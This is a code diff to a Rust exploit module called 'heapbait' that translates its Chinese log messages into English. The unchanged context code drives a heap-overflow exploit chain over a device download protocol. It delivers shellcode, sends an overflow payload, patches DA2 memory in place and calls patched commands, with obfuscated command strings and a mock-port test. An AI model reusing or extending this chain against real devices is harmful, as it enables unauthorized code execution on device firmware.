@@ -35,14 +35,17 @@ use crate::exploit::heapbait::{
 /// DA2 memory is patched in place and commands are re-registered.
 pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<(), XmlProtoError> {
     // ---- Stage 1: drop shellcode (NOP sled + hakujoudai) ----
-    info!("[HeapBait] 投放 shellcode ({} 字节)", plan.shellcode.len());
+    info!(
+        "[HeapBait] delivering shellcode ({} bytes)",
+        plan.shellcode.len()
+    );
     xml.send_cmd(&cmd::security_set_allinone_signature(AIO1_NAME))?;
     let mut reader = plan.shellcode.as_slice();
     let sent = xml.download_data(plan.shellcode.len(), &mut reader, &mut |_, _| {})?;
     // Absolute defense: bytes actually sent must match the declared length
     if sent != plan.shellcode.len() {
         return Err(XmlProtoError::Protocol(format!(
-            "HeapBait shellcode 发送字节数不符: {} != {}",
+            "HeapBait shellcode byte count mismatch: {} != {}",
             sent,
             plan.shellcode.len()
         )));
@@ -58,7 +61,9 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
     let payload = plan.overflow_payload();
     // Absolute defense: overflow payload must be exactly USB_DATA_SIZE + chunk-header length
     if payload.len() < USB_DATA_SIZE {
-        return Err(XmlProtoError::Protocol("HeapBait 溢出负载过短".into()));
+        return Err(XmlProtoError::Protocol(
+            "HeapBait overflow payload too short".into(),
+        ));
     }
     xml.read_data()?;
     xml.ack(None)?;
@@ -72,13 +77,16 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
     let _ = xml.read_ack();
     let _ = xml.lifetime_ack(cmd::XmlCmdLifetime::CmdEnd);
 
-    info!("[HeapBait] shellcode 落堆 @ 0x{:X}", plan.sled_addr);
+    info!(
+        "[HeapBait] shellcode placed on heap @ 0x{:X}",
+        plan.sled_addr
+    );
 
     // ---- Stage 4: write back DA2 patches (equal-length in-place rewrite) ----
     for chunk in &plan.da2_patches {
         let address = plan.da2_addr.wrapping_add(chunk.offset as u32);
         info!(
-            "[HeapBait] 写回 DA2 补丁 @ 0x{:X} ({} 字节)",
+            "[HeapBait] writing DA2 patch back @ 0x{:X} ({} bytes)",
             address,
             chunk.new.len()
         );
@@ -90,7 +98,7 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
         let n = xml.download_data(chunk.new.len(), &mut r, &mut |_, _| {})?;
         if n != chunk.new.len() {
             return Err(XmlProtoError::Protocol(format!(
-                "HeapBait 补丁块发送字节数不符: {} != {}",
+                "HeapBait patch block byte count mismatch: {} != {}",
                 n,
                 chunk.new.len()
             )));
@@ -102,7 +110,9 @@ pub fn run_heapbait(xml: &mut XmlProtocol<'_>, plan: &HeapBaitPlan) -> Result<()
     xml.send_cmd(&cmd::exp_call_func(plan.all_cmds))?;
     xml.lifetime_ack(cmd::XmlCmdLifetime::CmdEnd)?;
 
-    info!("[HeapBait] 利用链执行完毕（设备侧效果需真机验证）");
+    info!(
+        "[HeapBait] exploit chain executed (device-side effect requires real-device verification)"
+    );
     Ok(())
 }
 
@@ -153,7 +163,9 @@ mod tests {
         }
         fn read_exact(&mut self, buf: &mut [u8]) -> Result<usize, String> {
             if self.rx.len() < buf.len() {
-                return Err("mock: 读越界（脚本未预置足够应答）".into());
+                return Err(
+                    "mock: read out of bounds (script did not preset enough responses)".into(),
+                );
             }
             for b in buf.iter_mut() {
                 *b = self.rx.pop_front().unwrap();
@@ -266,13 +278,19 @@ mod tests {
 
         let mut xml = XmlProtocol::new(&mut port);
         let result = run_heapbait(&mut xml, &plan);
-        assert!(result.is_ok(), "时序仿真失败: {:?}", result);
+        assert!(result.is_ok(), "Timing simulation failed: {:?}", result);
 
         // assert key commands were actually sent (obf! restores plaintext at runtime)
         let write_guard = written.borrow();
         let writes = String::from_utf8_lossy(&write_guard);
-        assert!(writes.contains("EXP-PATCH-MEM"), "未下发 EXP-PATCH-MEM");
-        assert!(writes.contains("EXP-CALL-FUNC"), "未下发 EXP-CALL-FUNC");
+        assert!(
+            writes.contains("EXP-PATCH-MEM"),
+            "EXP-PATCH-MEM was not sent"
+        );
+        assert!(
+            writes.contains("EXP-CALL-FUNC"),
+            "EXP-CALL-FUNC was not sent"
+        );
         assert!(writes.contains("SECURITY-SET-ALLINONE-SIGNATURE"));
         // shellcode bytes actually entered the write stream
         for b in &plan.shellcode {
